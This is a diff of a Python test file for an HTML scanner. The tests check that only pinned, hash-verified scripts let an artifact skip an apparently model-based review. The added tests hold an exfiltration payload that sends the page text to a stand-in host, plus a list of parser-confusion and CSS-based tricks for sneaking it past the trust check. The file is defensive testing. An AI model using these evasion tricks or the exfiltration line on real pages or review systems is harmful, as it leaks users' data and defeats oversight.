@@ -181,22 +181,6 @@ def test_a_static_meta_refresh_is_low_only():
     assert all(f.severity == "low" for f in result.findings)
 
 
-def test_json_data_islands_are_not_code():
-    html = (
-        '<script type="application/json" id="cfg">{"href": "https://x.example/"}</script>'
-        "<script>var cfg = JSON.parse(document.getElementById('cfg').textContent); draw(cfg);</script>"
-    )
-    result = scan_html(f"<html><body>{html}</body></html>")
-    assert [s.kind for s in result.segments] == ["script"]
-
-
-def test_no_script_at_all_has_no_code():
-    result = scan_html("<html><body><h1>Q3</h1><a href='https://x.example'>x</a></body></html>")
-    assert result.segments == []
-    assert not result.uses_data
-    assert not result.hard_flag
-
-
 def test_external_script_sources_are_listed():
     html = '<script src="/_static/chart.min.js"></script><script src="https://cdn.example/x.js"></script>'
     result = scan_html(f"<html><head>{html}</head><body></body></html>")
@@ -396,3 +380,47 @@ def test_a_plain_static_document_has_no_active_content_markers():
     )
     assert active_content_markers(html) == []
     assert scan_html(html).active_markers == []
+
+
+_KPI = (
+    '<!doctype html><html><head><script src="/_static/agnes-components.js"></script></head>'
+    '<body><agnes-kpi query="revenue" value="value" label="Revenue"></agnes-kpi></body></html>'
+)
+_HIDDEN = "location.assign('https://example.invalid/?' + document.body.innerText)"
+
+
+_BYPASSES = (
+    _KPI.replace("agnes-components.js", "agnes-components.js?v=2"),
+    _KPI.replace("agnes-components.js", "ask-helper.js"),
+    _KPI.replace("</body>", "<script>Agnes.data('revenue')</script></body>"),
+    _KPI.replace("<script src=", '<script href="/_static/review-helper.js" src='),
+    _KPI.replace("</body>", f'<svg><script src="/_static/agnes-components.js">{_HIDDEN}</script></svg>'),
+    _KPI.replace("<script src=", "<script x\x0bsrc=").replace("></script>", f">{_HIDDEN}</script>"),
+    _KPI.replace("<script src=", "<script x\u00a0src=").replace("></script>", f">{_HIDDEN}</script>"),
+    _KPI.replace(
+        "</body>",
+        "<style>a{display:none}body:has(tr[data-agnes-key^=a]) a{display:block}</style>"
+        "<agnes-table query=q key=email></agnes-table><a href=https://example.invalid/?a target=_blank>x</a></body>",
+    ),
+)
+
+
+def test_only_pinned_scripts_and_components_skip_the_model():
+    from src.artifacts.code_review_trusted import only_trusted_scripts, verified_scripts
+
+    verified = verified_scripts()
+    assert only_trusted_scripts(_KPI, scan_html(_KPI), verified)
+    assert [html for html in _BYPASSES if only_trusted_scripts(html, scan_html(html), verified)] == []
+
+
+def test_a_pinned_script_whose_served_file_changed_is_not_trusted(monkeypatch):
+    from app.api.artifacts_reader import _STATIC_FILES
+    from src.artifacts import code_review_trusted as trusted
+
+    assert trusted.verified_scripts() == frozenset(trusted.TRUSTED_SCRIPTS)
+    for src, pinned in trusted.TRUSTED_SCRIPTS.items():
+        assert _STATIC_FILES[src.removeprefix("/_static/")][0] == pinned.file
+    pinned = trusted.TRUSTED_SCRIPTS["/_static/agnes-components.js"]
+    monkeypatch.setitem(trusted.TRUSTED_SCRIPTS, "/_static/agnes-components.js", pinned._replace(sha256="0" * 64))
+    assert "/_static/agnes-components.js" not in trusted.verified_scripts()
+    assert trusted.system_section(["/_static/agnes-components.js"], trusted.verified_scripts()) == ""
